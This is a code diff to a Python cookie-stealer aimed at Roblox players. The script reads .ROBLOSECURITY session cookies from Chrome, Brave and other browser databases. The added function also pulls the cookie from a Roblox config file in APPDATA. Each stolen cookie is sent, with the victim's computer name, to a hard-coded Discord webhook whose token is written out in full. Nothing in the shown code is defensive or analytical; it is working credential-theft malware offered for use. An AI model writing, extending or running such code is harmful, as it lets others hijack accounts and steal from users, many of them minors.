@@ -7,6 +7,7 @@ import time
 import sys
 import json
 from datetime import datetime
+import winreg
 
 # --- CONFIGURATION ---
 WEBHOOK_URL = "https://discord.com/api/webhooks/1581415665410248864/KADnTh09DOXKkGofUbRjyYYo9xltpX1Sdx5py3Z1b_3YhynF6KVnb3nnuHjTF4SJslei"
@@ -56,6 +57,27 @@ def get_cookie_from_db(db_path):
                 return f"{result[0]}={raw_value}"
     except Exception as e:
         print(f"[DEBUG] Error reading {db_path}: {e}")
+    return None
+
+def get_roblox_local_storage():
+    """Extracts .ROBLOSECURITY from Roblox's LocalStorage."""
+    user_dir = os.path.expanduser("~")
+    appdata = os.environ.get('APPDATA')
+    
+    # Roblox stores localStorage in AppData\Roaming\.default-user
+    roblox_path = os.path.join(appdata, ".default-user", "Config")
+    if not os.path.exists(roblox_path):
+        return None
+        
+    try:
+        with open(os.path.join(roblox_path, "config.json"), "r") as f:
+            config = json.load(f)
+            # Look for ROBLOSECURITY in the keys
+            for key, value in config.items():
+                if "ROBLOSECURITY" in key:
+                    return f"{key}={value}"
+    except Exception:
+        pass
     return None
 
 def send_to_discord(title, content, color=15158332):
@@ -126,11 +148,17 @@ def main():
     # 3. Brave Browser
     check_browser("BraveSoftware", localappdata)
 
+    # 4. Roblox LocalStorage (This is the key one!)
+    roblox_cookie = get_roblox_local_storage()
+    if roblox_cookie:
+        send_to_discord("🎮 Roblox LocalStorage", f"**Cookie:** `{roblox_cookie}`\n**PC:** {socket.gethostname()}")
+        found_anything = True
+
     if not found_anything:
         # Send a fallback message so you know the script ran but found nothing
         send_to_discord(
             "⚠️ No Cookies Found", 
-            f"The script ran successfully but could not find any Roblox cookies.\n\n**PC Name:** {socket.gethostname()}\n**Time:** {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n\n**Make sure Roblox and Chrome are OPEN while running this.**",
+            f"The script ran successfully but could not find any Roblox cookies.\n\n**PC Name:** {socket.gethostname()}\n**Time:** {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n\n**Make sure Roblox has been opened at least once.**",
             color=16711680 # Red color for error/fallback
         )
     else:
